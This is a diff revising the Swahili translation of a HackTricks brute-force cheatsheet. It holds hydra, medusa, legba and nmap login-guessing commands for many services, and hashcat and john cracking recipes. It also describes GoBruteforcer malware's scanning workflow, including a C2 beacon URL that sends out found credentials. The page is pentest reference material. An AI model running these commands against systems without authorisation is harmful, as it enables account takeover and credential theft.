@@ -1,10 +1,10 @@
-# <span class="translation-source-anchor" id="brute-force---muhtasari"></span><span class="translation-source-anchor" id="brute-force---cheatsheet"></span>Brute Force - Muhtasari wa Haraka
+# <span class="translation-source-anchor" id="brute-force---cheatsheet"></span>Brute Force - Karatasi ya Kudanganya
 
 {{#include ../banners/hacktricks-training.md}}
 
-## <span class="translation-source-anchor" id="taarifa-za-kuingia-chaguomsingi"></span><span class="translation-source-anchor" id="default-credentials"></span>Taarifa za Kuingia za Chaguo-msingi
+## <span class="translation-source-anchor" id="default-credentials"></span>Vitambulisho Chaguomsingi
 
-**Tafuta kwenye google** taarifa za kuingia za chaguo-msingi za teknolojia inayotumika, au **jaribu viungo hivi**:
+**Tafuta kwenye Google** vitambulisho chaguomsingi vya teknolojia inayotumika, au **jaribu viungo hivi**:
 
 - [**https://github.com/ihebski/DefaultCreds-cheat-sheet**](https://github.com/ihebski/DefaultCreds-cheat-sheet)
 - [**http://www.phenoelit.org/dpl/dpl.html**](http://www.phenoelit.org/dpl/dpl.html)
@@ -19,11 +19,11 @@
 - [**https://many-passwords.github.io/**](https://many-passwords.github.io)
 - [**https://theinfocentric.com/**](https://theinfocentric.com/)
 
-## <span class="translation-source-anchor" id="tengeneza-kamusi-zako-mwenyewe"></span><span class="translation-source-anchor" id="create-your-own-dictionaries"></span>**Unda Kamusi Zako Mwenyewe**
+## <span class="translation-source-anchor" id="create-your-own-dictionaries"></span>**Unda kamusi zako mwenyewe**
 
-Kusanya taarifa nyingi iwezekanavyo kuhusu mlengwa na utengeneze kamusi maalum. Zana zinazoweza kusaidia:
+Tafuta taarifa nyingi uwezavyo kuhusu lengo na utengeneze kamusi maalum. Zana zinazoweza kusaidia:
 
-### Crunch
+### <span class="translation-source-anchor" id="crunch"></span>Kukandamiza
 
 ```bash
 crunch 4 6 0123456789ABCDEF -o crunch1.txt #From length 4 to 6 using that alphabet
@@ -36,7 +36,7 @@ crunch 4 4 -f /usr/share/crunch/charset.lst mixalpha # Only length 4 using chars
 crunch 6 8 -t ,@@^^%%
 ```
 
-### <span class="translation-source-anchor" id="wordlists-za-tovuti"></span><span class="translation-source-anchor" id="website-based-wordlists"></span>Orodha za maneno zinazotegemea tovuti
+### <span class="translation-source-anchor" id="website-based-wordlists"></span>Orodha za maneno zinazotegemea tovuti
 
 ```bash
 # Cewl gets words from the victims page
@@ -51,7 +51,7 @@ cat /path/to/js-urls.txt | python3 getjswords.py
 
 ### [CUPP](https://github.com/Mebus/cupp)
 
-Tengeneza nywila kulingana na unachojua kuhusu mwathiriwa (majina, tarehe...)
+Tengeneza manenosiri kulingana na unachojua kuhusu mwathiriwa (majina, tarehe...)
 
 ```
 python3 cupp.py -h
@@ -59,7 +59,7 @@ python3 cupp.py -h
 
 ### [Wister](https://github.com/cycurity/wister)
 
-Zana ya kutengeneza orodha za maneno ambayo hukuruhusu kutoa mkusanyiko wa maneno na kuunda matoleo mbalimbali kutokana nayo, ili kupata orodha ya maneno ya kipekee na inayofaa kutumika kwa lengo mahususi.
+Zana ya kutengeneza orodha ya maneno inayokuruhusu kutoa seti ya maneno, na hivyo kukuwezesha kuunda tofauti mbalimbali za maneno hayo na kutengeneza orodha ya maneno ya kipekee na bora kwa matumizi dhidi ya lengo mahususi.
 
 ```bash
 python3 wister.py -w jane doe 2022 summer madrid 1998 -c 1 2 3 4 5 -o wordlist.lst
@@ -95,19 +95,19 @@ Finished in 0.920s.
 - [**https://hashkiller.io/listmanager**](https://hashkiller.io/listmanager)
 - [**https://github.com/Karanxa/Bug-Bounty-Wordlists**](https://github.com/Karanxa/Bug-Bounty-Wordlists)
 
-## <span class="translation-source-anchor" id="mtiririko-wa-kazi-wa-bruteforcer-kwenye-mtandao-mzima-mafunzo-kutoka-kwa-scanners-za-go"></span><span class="translation-source-anchor" id="internet-wide-bruteforcer-workflow-lessons-from-go-based-scanners"></span>Mtiririko wa kazi wa brute-force kwenye intaneti nzima (mafunzo kutoka kwa skana zilizotengenezwa kwa Go)
+## <span class="translation-source-anchor" id="internet-wide-bruteforcer-workflow-lessons-from-go-based-scanners"></span>Mtiririko wa kazi wa uvunjaji wa nywila kwenye mtandao mzima (mafunzo kutoka kwa vichanganuzi vilivyoandikwa kwa Go)
 
-Tabia zifuatazo zilionekana katika mtiririko wa kazi wa skanning wa malware ya GoBruteforcer; thamani halisi zinahusu sampuli husika.<sup>[[1]](#references)</sup>
+Tabia zifuatazo zilionekana katika mtiririko wa kazi wa kuchanganua wa programu hasidi ya GoBruteforcer; thamani halisi hutegemea sampuli.<sup>[[1]](#references)</sup>
 
-- Dumisha **makundi ya worker yaliyorekebishwa kulingana na usanifu** (kwa mfano, worker 95 wanaofanya kazi kwa wakati mmoja kwenye `x86_64/arm64`, 85 kwenye `i686`, 35 kwenye `armv5tel`, na 50 kwa chaguo-msingi kwenye usanifu mwingine), kagua worker wanaofanya kazi kila sekunde, na anzisha mbadala idadi yao inapokuwa chini ya lengo; kila worker hushughulikia IP moja lengwa tu kabla ya kusitisha kazi.
-- Zalisha **anwani za IPv4 za umma kwa nasibu** lakini ondoa masafa ambayo kwa wazi hayawezi kuelekezwa na masafa yaliyochaguliwa kuepukwa na waendeshaji: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, multicast `>=224.0.0.0/4`, masafa yenye huduma nyingi za cloud ya `/8`s (`3/15/16/56`) na masafa ya `/8`s yanayohusishwa na DoD (`6/7/11/21/22/26/28/29/30/33/55/214/215`).
-- **Chunguza port ya huduma** kwa muda mfupi wa kusubiri (~2s) kabla ya kujaribu **kuingia bila usimbaji fiche** (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin kupitia HTTP/80), na tumia **orodha ndogo ya vitambulisho vya kuingia iliyojengwa ndani** ikiwa upataji wa vitambulisho vya kuingia kutoka C2 utashindwa.
-- **Toa taarifa za malengo yaliyopatikana** kupitia ishara fupi za HTTP GET kama `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (misimbo ya huduma kama `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`) huku ukitumia tena User-Agent ya kawaida ya kivinjari ili kutoonekana tofauti.
-- **Jaribio la vitambulisho vingi kwenye phpMyAdmin** linaweza kufanya brute-force kwenye takribani njia 80 zinazowezekana kwa kutumia `GET /index.php?lang=en`, kutambua viashiria vya PMA (mandhari ya `pmahomme`/`phpmyadmin.css`/`navigation.php`) na kuchanganua `codemirror.css?v=X.Y.Z` ili kuchagua njia ya uthibitishaji: matoleo `<4.9` hukubali vigezo vya GET `pma_username`/`pma_password`; matoleo `>=4.9` hutumia POST yenye `server=1`, CSRF `token`, na vitambulisho vilevile vya kuingia.
+- Dumisha **makundi ya wafanyakazi yaliyorekebishwa kwa usanifu** (kwa mfano, wafanyakazi 95 wanaofanya kazi kwa wakati mmoja kwenye `x86_64/arm64`, 85 kwenye `i686`, 35 kwenye `armv5tel`, na 50 kwa chaguomsingi kwenye usanifu mwingine), kagua wafanyakazi wanaofanya kazi kila sekunde, na anzisha wengine kuchukua nafasi pale idadi inaposhuka chini ya lengo; kila mfanyakazi hushughulikia anwani moja tu ya IP lengwa kabla ya kuondoka.
+- Tengeneza **anwani za IPv4 za umma nasibu** lakini uondoe zile zilizo wazi kuwa haziwezi kuelekezwa na masafa fulani ambayo waendeshaji huepuka: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, anwani za multicast `>=224.0.0.0/4`, `/8` zinazotumiwa sana na watoa huduma za wingu (`3/15/16/56`) na `/8` zinazohusishwa na Idara ya Ulinzi ya Marekani (`6/7/11/21/22/26/28/29/30/33/55/214/215`).
+- **Chunguza mlango wa huduma** kwa muda mfupi wa kusubiri (~2s) kabla ya kujaribu **kuingia bila usimbaji fiche** (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin kupitia HTTP/80), na ikiwa upakuaji wa vitambulisho vya C2 hautafaulu, tumia **orodha ndogo iliyojengewa ndani ya vitambulisho** .
+- **Toa matokeo yaliyopatikana** kupitia maombi madogo ya HTTP GET ya kuashiria, kama vile `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (misimbo ya huduma kama `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), huku ukitumia tena User-Agent ya kawaida ya kivinjari ili kuficha shughuli.
+- **Kujaribu nywila nyingi za phpMyAdmin** kunaweza kuchunguza takriban njia 80 zinazowezekana kwa kutumia `GET /index.php?lang=en`, kutambua viashiria vya PMA (mandhari ya `pmahomme`/`phpmyadmin.css`/`navigation.php`) na kuchanganua `codemirror.css?v=X.Y.Z` ili kubaini njia ya uthibitishaji: matoleo ya `<4.9` yanakubali vigezo vya GET `pma_username`/`pma_password`; matoleo ya `>=4.9` hutumia POST yenye `server=1`, tokeni ya CSRF `token`, na vitambulisho vilevile.
 
 ## <span class="translation-source-anchor" id="services"></span>Huduma
 
-Zimepangwa kialfabeti kwa jina la huduma.
+Yamepangwa kialfabeti kulingana na jina la huduma.
 
 ### AFP
 
@@ -156,7 +156,7 @@ msf> use auxiliary/scanner/couchdb/couchdb_login
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst localhost -s 5984 http-get /
 ```
 
-### <span class="translation-source-anchor" id="docker-registry"></span>Rejista ya Docker
+### Docker Registry
 
 ```
 hydra -L /usr/share/brutex/wordlists/simple-users.txt  -P /usr/share/brutex/wordlists/password.lst 10.10.10.10 -s 5000 https-get /v2/
@@ -177,11 +177,11 @@ medusa -u root -P 500-worst-passwords.txt -h <IP> -M ftp
 legba ftp --username admin --password wordlists/passwords.txt --target localhost:21
 ```
 
-### <span class="translation-source-anchor" id="brute-ya-kawaida-ya-http"></span><span class="translation-source-anchor" id="http-generic-brute"></span>Brute force ya jumla ya HTTP
+### <span class="translation-source-anchor" id="http-generic-brute"></span>Brute ya kawaida ya HTTP
 
 #### [**WFuzz**](../pentesting-web/web-tool-wfuzz.md)
 
-### <span class="translation-source-anchor" id="http-basic-auth"></span>Uthibitishaji wa Msingi wa HTTP
+### <span class="translation-source-anchor" id="http-basic-auth"></span>Uthibitishaji wa HTTP Basic
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst sizzle.htb.local http-get /certsrv/
@@ -204,7 +204,7 @@ hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordl
 # Use https-post-form mode for https
 ```
 
-Kwa http**s** unapaswa kubadilisha kutoka "http-post-form" hadi "**https-post-form"**
+Kwa http**s** unahitaji kubadilisha kutoka "http-post-form" hadi "**https-post-form"**
 
 ### <span class="translation-source-anchor" id="http---cms----wordpress-joomla-or-drupal-or-moodle"></span>**HTTP - CMS --** (W)ordpress, (J)oomla au (D)rupal au (M)oodle
 
@@ -345,13 +345,13 @@ nmap --script oracle-brute -p 1521 --script-args oracle-brute.sid=<SID> <IP>
 legba oracle --target localhost:1521 --oracle-database SYSTEM --username admin --password data/passwords.txt
 ```
 
-Ili kutumia **oracle_login** pamoja na **patator**, unahitaji **kusakinisha**:
+Ili kutumia **oracle_login** na **patator** unahitaji **kusakinisha**:
 
 ```bash
 pip3 install cx_Oracle --upgrade
 ```
 
-[Brute force ya hash za OracleSQL nje ya mtandao](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**matoleo 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** na **11.2.0.3**):
+[Uvinjari wa nguvu wa heshi za OracleSQL nje ya mtandao](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**matoleo 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** na **11.2.0.3**):
 
 ```bash
  nmap -p1521 --script oracle-brute-stealth --script-args oracle-brute-stealth.sid=DB11g -n 10.11.21.30
@@ -384,7 +384,7 @@ legba pgsql --username admin --password wordlists/passwords.txt --target localho
 
 ### PPTP
 
-Unaweza kupakua kifurushi cha `.deb` ili kukisakinisha kutoka [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)]
+Unaweza kupakua kifurushi cha `.deb` ili kusakinisha kutoka [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)
 
 ```bash
 sudo dpkg -i thc-pptp-bruter*.deb #Install the package
@@ -410,7 +410,7 @@ legba redis --target localhost:6379 --username admin --password data/passwords.t
 
 ### Rexec
 
-Kwa tabia ya huduma ya Rexec inayothibitishwa kwa nenosiri, angalia [Upimaji wa kupenya wa Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md).
+Kwa maelezo kuhusu jinsi huduma ya Rexec inavyofanya kazi kwa uthibitishaji wa nenosiri, tazama [Kujaribu usalama wa Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md).
 
 ```bash
 hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
@@ -418,7 +418,7 @@ hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
 
 ### Rlogin
 
-Kwa uthibitishaji wa host zinazoaminika na ufikiaji wa terminal, tazama [Upimaji wa usalama wa Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp).
+Kwa maelezo kuhusu uthibitishaji wa seva pangishi zinazoaminika na ufikiaji wa terminali, tazama [Kujaribu usalama wa Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp).
 
 ```bash
 hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
@@ -426,7 +426,7 @@ hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
 
 ### Rsh
 
-Kwa uthibitishaji wa mwenyeji anayeaminika na amri za mbali, angalia [Upimaji wa kupenya wa Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp).
+Kwa maelezo kuhusu uthibitishaji wa seva pangishi zinazoaminika na amri za mbali, tazama [Kujaribu usalama wa Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp).
 
 ```bash
 hydra -L <Username_list> rsh://<Victim_IP> -v -V
@@ -517,13 +517,13 @@ legba ssh --username admin --password wordlists/passwords.txt --target localhost
 legba ssh --username admin --password '@/some/path/*' --ssh-auth-mode key --target localhost:22
 ```
 
-#### <span class="translation-source-anchor" id="ssh-keys-dhaifu--prng-inayotabirika-ya-debian"></span><span class="translation-source-anchor" id="weak-ssh-keys--debian-predictable-prng"></span>Funguo dhaifu za SSH / PRNG inayotabirika ya Debian
+#### <span class="translation-source-anchor" id="weak-ssh-keys--debian-predictable-prng"></span>Ufunguo dhaifu wa SSH / PRNG inayotabirika ya Debian
 
-Baadhi ya mifumo ina dosari zinazojulikana katika mbegu ya nambari nasibu inayotumika kuzalisha nyenzo za kriptografia. Hili linaweza kupunguza sana idadi ya funguo zinazowezekana, na hivyo kuwezesha kuzijaribu kwa brute force kwa zana kama [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute). Seti za funguo dhaifu zilizozalishwa mapema zinapatikana pia, kama [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh).
+Baadhi ya mifumo ina udhaifu unaojulikana katika mbegu nasibu inayotumiwa kutengeneza nyenzo za kriptografia. Hii inaweza kusababisha nafasi ya funguo kupungua sana, na funguo hizo zinaweza kubruteforcewa kwa zana kama vile [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute). Seti za funguo dhaifu zilizozalishwa awali pia zinapatikana, kama vile [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh).
 
 ### <span class="translation-source-anchor" id="stomp-activemq-rabbitmq-hornetq-and-openmq"></span>STOMP (ActiveMQ, RabbitMQ, HornetQ na OpenMQ)
 
-Itifaki ya maandishi ya STOMP ni itifaki ya utumaji ujumbe inayotumika sana na **inaruhusu mawasiliano na mwingiliano bila vikwazo na huduma maarufu za foleni za ujumbe** kama RabbitMQ, ActiveMQ, HornetQ, na OpenMQ. Inatoa njia iliyosanifishwa na yenye ufanisi ya kubadilishana ujumbe na kutekeleza shughuli mbalimbali za utumaji ujumbe.
+Itifaki ya maandishi ya STOMP ni itifaki ya ujumbe inayotumiwa sana ambayo **huruhusu mawasiliano na mwingiliano usio na mshono na huduma maarufu za foleni za ujumbe** kama vile RabbitMQ, ActiveMQ, HornetQ na OpenMQ. Hutoa mbinu sanifu na bora ya kubadilishana ujumbe na kutekeleza shughuli mbalimbali za ujumbe.
 
 ```bash
 legba stomp --target localhost:61613 --username admin --password data/passwords.txt
@@ -570,23 +570,23 @@ crackmapexec winrm <IP> -d <Domain Name> -u usernames.txt -p passwords.txt
 ```
 
 
-## <span class="translation-source-anchor" id="ndani"></span><span class="translation-source-anchor" id="local"></span>Ya ndani
+## <span class="translation-source-anchor" id="local"></span>Ndani ya kifaa
 
-### <span class="translation-source-anchor" id="hifadhidata-za-cracking-mtandaoni"></span><span class="translation-source-anchor" id="online-cracking-databases"></span>Hifadhidata za mtandaoni za kuvunja hash
+### <span class="translation-source-anchor" id="online-cracking-databases"></span>Hifadhidata za mtandaoni za kuvunja nywila
 
-- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 & SHA1)
-- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 yenye au isiyo na ESS/SSP na yenye thamani yoyote ya challenge)
-- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Hash, rekodi za WPA2, na mafaili ya kumbukumbu ya MSOffice, ZIP, PDF...)
-- [https://crackstation.net/](https://crackstation.net) (Hash)
+- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 na SHA1)
+- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 yenye au bila ESS/SSP na yenye thamani yoyote ya changamoto)
+- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Hashi, nakala za trafiki za WPA2, na kumbukumbu za MSOffice, ZIP, PDF...)
+- [https://crackstation.net/](https://crackstation.net) (Hashi)
 - [https://md5decrypt.net/](https://md5decrypt.net) (MD5)
-- [https://gpuhash.me/](https://gpuhash.me) (Hash na hash za faili)
-- [https://hashes.org/search.php](https://hashes.org/search.php) (Hash)
-- [https://www.cmd5.org/](https://www.cmd5.org) (Hash)
+- [https://gpuhash.me/](https://gpuhash.me) (Hashi na hashi za faili)
+- [https://hashes.org/search.php](https://hashes.org/search.php) (Hashi)
+- [https://www.cmd5.org/](https://www.cmd5.org) (Hashi)
 - [https://hashkiller.co.uk/Cracker](https://hashkiller.co.uk/Cracker) (MD5, NTLM, SHA1, MySQL5, SHA256, SHA512)
 - [https://www.md5online.org/md5-decrypt.html](https://www.md5online.org/md5-decrypt.html) (MD5)
 - [http://reverse-hash-lookup.online-domain-tools.com/](http://reverse-hash-lookup.online-domain-tools.com)
 
-Angalia hili kabla ya kujaribu kuvunja Hash kwa brute force.
+Angalia hili kabla ya kujaribu kulazimisha Hash kwa nguvu.
 
 ### ZIP
 
@@ -606,9 +606,9 @@ hashcat.exe -m 13600 -a 0 .\hashzip.txt .\wordlists\rockyou.txt
 .\hashcat.exe -m 13600 -i -a 0 .\hashzip.txt #Incremental attack
 ```
 
-#### <span class="translation-source-anchor" id="shambulio-la-zip-kwa-kutumia-maandishi-ya-kawaida-yanayojulikana"></span><span class="translation-source-anchor" id="known-plaintext-zip-attack"></span>Shambulio la ZIP kwa kutumia maandishi ya wazi yanayojulikana
+#### <span class="translation-source-anchor" id="known-plaintext-zip-attack"></span>Shambulio la ZIP kwa kutumia maandishi tambulika
 
-Tumia [`bkcrack`](https://github.com/kimci86/bkcrack) dhidi ya maingizo ya **ZipCrypto** unapojua angalau baiti 12 za mkondo kabla ya kusimbwa kwa njia fiche, zikiwemo baiti 8 zinazofuatana. Ingizo lililohifadhiwa hufichua baiti asili za faili kama mkondo huo. Kwa ingizo la DEFLATE, kujua faili asili pekee hakutoshi: shambulio linahitaji baiti zilizobanwa zinazolingana, ambazo hutegemea programu ya kubana na mipangilio yake. `bkcrack` hurejesha funguo za ndani; kurejesha nenosiri asili si lazima.<sup>[[16]](#references)[[17]](#references)</sup> Tazama [Mbinu za ZIP](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) kwa uchunguzi wa awali wa muundo wa ZIP.
+Tumia [`bkcrack`](https://github.com/kimci86/bkcrack) dhidi ya maingizo ya **ZipCrypto** unapojua angalau baiti 12 za mtiririko kabla ya usimbaji fiche, zikiwemo baiti 8 zinazofuatana. Ingizo lililohifadhiwa bila kubanwa hufichua baiti za faili asili kama mtiririko huo. Kwa ingizo la DEFLATE, kujua tu faili asili hakutoshi: shambulio linahitaji baiti zilizobanwa zinazolingana, ambazo hutegemea programu na mipangilio ya kubana. `bkcrack` hurejesha funguo za ndani; kurejesha nenosiri asili ni hiari.<sup>[[16]](#references)[[17]](#references)</sup> Tazama [mbinu za ZIP](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) kwa uchunguzi wa awali wa muundo wa ZIP.
 
 ```bash
 bkcrack -L encrypted.zip  # identify ZipCrypto and Store/Deflate entries
@@ -646,7 +646,7 @@ qpdf --password=<PASSWORD> --decrypt encrypted.pdf plaintext.pdf
 
 ### <span class="translation-source-anchor" id="pdf-owner-password"></span>Nenosiri la Mmiliki wa PDF
 
-Ili kuvunja nenosiri la Mmiliki wa PDF, angalia hapa: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
+Ili kubaini nenosiri la Mmiliki wa PDF, angalia hapa: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
 
 ### JWT
 
@@ -662,7 +662,7 @@ python jwt2john.py eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJkYXRhIjoie1widXNlcm5h
 john jwt.john #It does not work with Kali-John
 ```
 
-### <span class="translation-source-anchor" id="ntlm-cracking"></span>Kuvunja NTLM
+### <span class="translation-source-anchor" id="ntlm-cracking"></span>Uvunaji wa NTLM
 
 ```bash
 Format:USUARIO:ID:HASH_LM:HASH_NT:::
@@ -680,7 +680,7 @@ keepass2john -k <file-password> file.kdbx > hash # The keepass is also using a f
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
 ```
 
-### Keberoasting
+### <span class="translation-source-anchor" id="keberoasting"></span>Uvunaji wa Kerberoasting
 
 ```bash
 john --format=krb5tgs --wordlist=passwords_kerb.txt hashes.kerberoast
@@ -690,7 +690,7 @@ hashcat -m 13100 --force -a 0 hashes.kerberoast passwords_kerb.txt
 
 ### <span class="translation-source-anchor" id="lucks-image"></span>Picha ya Lucks
 
-#### <span class="translation-source-anchor" id="mbinu-1"></span><span class="translation-source-anchor" id="method-1"></span>Mbinu ya 1
+#### <span class="translation-source-anchor" id="method-1"></span>Mbinu ya 1
 
 Sakinisha: [https://github.com/glv2/bruteforce-luks](https://github.com/glv2/bruteforce-luks)
 
@@ -701,7 +701,7 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-#### <span class="translation-source-anchor" id="mbinu-ya-2"></span><span class="translation-source-anchor" id="method-2"></span>Mbinu 2
+#### <span class="translation-source-anchor" id="method-2"></span>Mbinu ya 2
 
 ```bash
 cryptsetup luksDump backup.img #Check that the payload offset is set to 4096
@@ -737,12 +737,12 @@ john --wordlist=/usr/share/wordlists/rockyou.txt ./hash
 
 Tumia [https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py) kisha john
 
-### <span class="translation-source-anchor" id="open-office-safu-wima-iliyolindwa-kwa-nenosiri"></span><span class="translation-source-anchor" id="open-office-pwd-protected-column"></span>Safu Wima ya Open Office Iliyolindwa kwa Nenosiri
+### <span class="translation-source-anchor" id="open-office-pwd-protected-column"></span>Safu Wima Iliyolindwa kwa Nenosiri katika Open Office
 
-Ikiwa una faili ya xlsx yenye safu wima iliyolindwa kwa nenosiri, unaweza kuondoa ulinzi huo:
+Ikiwa una faili ya xlsx yenye safu wima iliyolindwa kwa nenosiri, unaweza kuiondoa ulinzi:
 
-- **Ipandishe kwenye google drive** na nenosiri litaondolewa kiotomatiki
-- Ili **kuondoa** ulinzi huo **mwenyewe**:
+- **Pakia kwenye google drive** na nenosiri litaondolewa kiotomatiki
+- Ili **kuliondoa** **mwenyewe**:
 
 ```bash
 unzip file.xlsx
@@ -764,25 +764,25 @@ crackpkcs12 -d /usr/share/wordlists/rockyou.txt ./cert.pfx
 
 ## <span class="translation-source-anchor" id="tools"></span>Zana
 
-**Mifano ya hash:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
+**Mifano ya heshi:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
 
-### Hash-identifier
+### <span class="translation-source-anchor" id="hash-identifier"></span>Kitambulishi cha heshi
 
 ```bash
 hash-identifier
 > <HASH>
 ```
 
-### <span class="translation-source-anchor" id="wordlists-1"></span>Orodha za Maneno
+### <span class="translation-source-anchor" id="wordlists-1"></span>Orodha za maneno
 
 - **Rockyou**
-- [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
+- [**Orodha za Maneno Zinazowezekana**](https://github.com/berzerk0/Probable-Wordlists)
 - [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
-- [**Seclists - Passwords**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
+- [**Seclists - Manenosiri**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
 ### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**Zana za Kutengeneza Orodha za Maneno**
 
-- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** Kizalishaji cha hali ya juu cha mifuatano ya vitufe vya kibodi chenye herufi za msingi, ramani ya vitufe na njia zinazoweza kusanidiwa.
+- [**kwprocessor**](https://github.com/hashcat/kwprocessor): Jenereta ya hali ya juu ya mipangilio ya vitufe, yenye herufi msingi, ramani ya vitufe na njia zinazoweza kusanidiwa.
 
 ```bash
 kwp64.exe basechars\custom.base keymaps\uk.keymap routes\2-to-10-max-3-direction-changes.route -o D:\Tools\keywalk.txt
@@ -790,7 +790,7 @@ kwp64.exe basechars\custom.base keymaps\uk.keymap routes\2-to-10-max-3-direction
 
 ### <span class="translation-source-anchor" id="john-mutation"></span>Mabadiliko ya John
 
-Soma _**/etc/john/john.conf**_ na usanidi faili hiyo
+Soma _**/etc/john/john.conf**_ na uisanidi
 
 ```bash
 john --wordlist=words.txt --rules --stdout > w_mutated.txt
@@ -803,17 +803,17 @@ john --wordlist=words.txt --rules=all --stdout > w_mutated.txt #Apply all rules
 
 - **Shambulio la orodha ya maneno** (`-a 0`) kwa kutumia kanuni
 
-**Hashcat** tayari inakuja na **folda yenye kanuni** lakini unaweza kupata [**kanuni nyingine zinazovutia hapa**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules).
+**Hashcat** tayari ina **folda yenye kanuni** , lakini unaweza kupata [**kanuni nyingine za kuvutia hapa**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules).
 
 ```
 hashcat.exe -a 0 -m 1000 C:\Temp\ntlm.txt .\rockyou.txt -r rules\best64.rule
 ```
 
-#### <span class="translation-source-anchor" id="eleza-na-chambua-faili-za-rules"></span><span class="translation-source-anchor" id="explain-and-profile-rule-files"></span>Eleza na chambua faili za kanuni
+#### <span class="translation-source-anchor" id="explain-and-profile-rule-files"></span>Eleza na tengeneza wasifu wa faili za kanuni
 
-Kanuni za Hashcat hutekeleza opcode kutoka kushoto kwenda kulia. Ni rahisi kuelewa mpangilio huu vibaya shughuli zinapofanyika katika nafasi ya sifuri: `^e ^h ^t` huongeza `e` mwanzoni, kisha `h`, halafu `t`, na hivyo hubadilisha `password` kuwa `thepassword`. Ubadilishaji wa herufi hulinganisha byte kwa kutofautisha herufi kubwa na ndogo, kwa hiyo kanuni kama `sa@` haina athari kwa `A` iliyoandikwa kwa herufi kubwa. Jaribu kanuni usizozifahamu kwa maneno msingi yanayowakilisha herufi ndogo, herufi kubwa, na mchanganyiko wa herufi kubwa na ndogo kabla ya kutumia muda wa GPU kuziendesha.<sup>[[6]](#references)[[9]](#references)</sup>
